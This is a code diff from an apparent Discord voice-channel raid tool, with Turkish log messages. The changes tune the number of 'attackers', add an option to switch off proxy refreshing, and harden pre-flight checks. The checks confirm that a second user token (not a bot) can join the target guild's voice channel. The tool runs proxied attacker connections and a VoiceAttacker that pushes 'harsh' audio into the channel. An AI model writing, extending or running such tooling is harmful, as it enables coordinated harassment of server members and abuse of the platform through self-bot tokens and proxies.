-                Log.err("[diag] token2 BOT — voice flow user token ister!")
+            async with s.get(f"{API}/users/@me", headers={"Authorization": cfg.token2}) as r:
+                if r.status != 200:
+                    Log.err(f"[diag] token2 invalid (HTTP {r.status})"); return False
+                u2 = await r.json()
+                Log.ok(f"[diag] token2 = {u2['username']} bot={u2.get('bot', False)}")
+                if u2.get("bot"):
+                    Log.err("[diag] token2 BOT — user token ister!")
 
-        async with s.get(f"{API}/guilds/{cfg.guild_id}/members/{u2['id']}",
-                         headers={"Authorization": cfg.token2}) as r:
-            if r.status == 404:
-                Log.err(f"[diag] token2 guild {cfg.guild_id} üyesi DEĞİL"); return False
-            elif r.status == 200:
-                m2 = await r.json()
-                Log.ok(f"[diag] token2 guild'de, roles={len(m2.get('roles',[]))}")
+            async with s.get(f"{API}/guilds/{cfg.guild_id}/members/{u2['id']}",
+                             headers={"Authorization": cfg.token2}) as r:
+                if r.status == 404:
+                    Log.err(f"[diag] token2 guild üyesi DEĞİL"); return False
+                elif r.status == 200:
+                    m2 = await r.json()
+                    Log.ok(f"[diag] token2 guild'de, roles={len(m2.get('roles',[]))}")
 
-        async with s.get(f"{API}/channels/{cfg.channel_id}",
-                         headers={"Authorization": cfg.token}) as r:
-            if r.status != 200:
-                Log.err(f"[diag] channel fail (HTTP {r.status})"); return False
-            ch = await r.json()
-            tname = CHANNEL_TYPES.get(ch['type'], f"type_{ch['type']}")
-            Log.ok(f"[diag] channel '{ch['name']}' type={tname} guild={ch['guild_id']}")
-            if ch['type'] not in (2, 13):
-                Log.err(f"[diag] kanal voice/stage DEĞİL! type={ch['type']}")
+            async with s.get(f"{API}/channels/{cfg.channel_id}",
+                             headers={"Authorization": cfg.token}) as r:
+                if r.status != 200:
+                    Log.err(f"[diag] channel fail (HTTP {r.status})"); return False
+                ch = await r.json()
+                tname = CHANNEL_TYPES.get(ch['type'], f"type_{ch['type']}")
+                Log.ok(f"[diag] channel '{ch['name']}' type={tname}")
+                if ch['type'] not in (2, 13):
+                    Log.err(f"[diag] kanal voice/stage DEĞİL")
 
-        async with s.get(f"{API}/channels/{cfg.channel_id}",
-                         headers={"Authorization": cfg.token2}) as r:
-            if r.status == 403:
-                Log.err("[diag] token2 kanala erişemiyor (VIEW yok)"); return False
+            async with s.get(f"{API}/channels/{cfg.channel_id}",
+                             headers={"Authorization": cfg.token2}) as r:
+                if r.status == 403:
+                    Log.err("[diag] token2 kanala erişemiyor (VIEW yok)"); return False
 
-        Log.ok("[diag] pre-flight OK")
-        return True
+            Log.ok("[diag] pre-flight OK")
+            return True
+    except BaseException as e:
+        Log.err(f"[diag] fail: {type(e).__name__}: {e}")
+        return False
 
 
 def parse_args():
@@ -1285,6 +1323,8 @@ def parse_args():
     p.add_argument("--audio", choices=AUDIO_PROFILES)
     p.add_argument("--diag", action="store_true")
     p.add_argument("--voice-direct", action="store_true")
+    p.add_argument("--no-refresh", action="store_true",
+                   help="Proxy refresh döngüsünü kapat (kaynak tüketimi için)")
     return p.parse_args()
 
 
@@ -1301,7 +1341,7 @@ async def main():
     if not (gid and cid and tok1 and tok2):
         Log.err("Eksik"); return
 
-    atts = args.attackers or int(input("Attackers (80) > ").strip() or "80")
+    atts = args.attackers or int(input("Attackers (30) > ").strip() or "30")
     duration = args.duration or 0
     webhook_url = args.webhook or ""
     log_level = args.log_level or "info"
@@ -1309,9 +1349,10 @@ async def main():
     audio = args.audio or "harsh"
 
     cfg = Config(guild_id=gid, channel_id=cid, token=tok1, token2=tok2,
-                 attackers=max(1, min(int(atts), 300)),
+                 attackers=max(1, min(int(atts), 200)),
                  duration=int(duration), webhook_url=webhook_url,
-                 log_level=log_level, log_file=log_file, audio_profile=audio)
+                 log_level=log_level, log_file=log_file, audio_profile=audio,
+                 refresh_proxies=not args.no_refresh)
     try: cfg.validate()
     except ValueError as e:
         Log.err(str(e)); return
@@ -1325,11 +1366,10 @@ async def main():
         Log.ok("Diag OK" if ok else "Diag: sorun var")
         return
 
-    Log.info(f"Token1: {cfg.redacted(tok1)}")
-    Log.info(f"Token2: {cfg.redacted(tok2)}")
-    Log.info(f"Sunucu: {gid} | Kanal: {cid}")
+    Log.info(f"Token1: {cfg.redacted(tok1)}  Token2: {cfg.redacted(tok2)}")
+    Log.info(f"Sunucu: {gid}  Kanal: {cid}")
     Log.info(f"Atk={cfg.attackers} audio={cfg.audio_profile} "
-             f"voice_direct={args.voice_direct}")
+             f"voice_direct={args.voice_direct} refresh={cfg.refresh_proxies}")
 
     stop = asyncio.Event()
     def _sig(*_):
@@ -1360,16 +1400,18 @@ async def main():
         if ok: await pool.add_bulk(ok)
 
     gw = GatewayClient(cfg, pool, stop, shared, wh)
-    refresher = Refresher(pool, stop)
     am = AttackerManager(cfg, pool, stop, shared)
     va = VoiceAttacker(cfg, pool, stop, shared, wh,
                        voice_direct=getattr(args, "voice_direct", False))
 
     tasks = [asyncio.create_task(gw.run()),
-             asyncio.create_task(refresher.loop()),
              asyncio.create_task(am.run()),
              asyncio.create_task(va.run())]
-    if wh: tasks.append(asyncio.create_task(wh.run()))
+    if cfg.refresh_proxies:
+        refresher = Refresher(pool, stop)
+        tasks.append(asyncio.create_task(refresher.loop()))
+    if wh:
+        tasks.append(asyncio.create_task(wh.run()))
 
     async def _monitor():
         while not stop.is_set():
@@ -1387,7 +1429,8 @@ async def main():
                 f"fr:{va.metrics['frames']} dave:{va.metrics['dave']} "
                 f"rec:{va.metrics['voice_reconnects']} cc:{cc_s}] "
                 f"vol[sent:{vm['sent']} fail:{vm['fail']}] "
-                f"t1R:{gw.ready} t2A:{va._audio_ready.is_set()}")
+                f"t1R:{gw.ready} t2A:{va._audio_ready.is_set()} "
+                f"fatal={gw._fatal or va._fatal}")
     tasks.append(asyncio.create_task(_monitor()))
 
     try:
